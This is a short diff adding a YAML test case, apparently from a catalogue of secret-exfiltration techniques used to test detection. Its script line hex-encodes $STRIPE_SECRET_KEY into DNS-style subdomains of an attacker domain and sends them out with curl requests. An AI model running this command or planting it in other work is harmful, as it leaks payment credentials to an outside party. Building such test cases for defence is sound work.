@@ -1,0 +1,6 @@
+id: encoding-06-dns-subdomains
+title: Hex of the key as DNS-style subdomains
+category: encoding
+description: "The key, hex-encoded, cut into 40-character labels of hostnames under an attacker domain (the hostname is the payload)."
+script: |
+  for h in $(python3 "$KH_LIB/dnsx.py" "$STRIPE_SECRET_KEY"); do curl -s -o /dev/null "https://$h/"; done
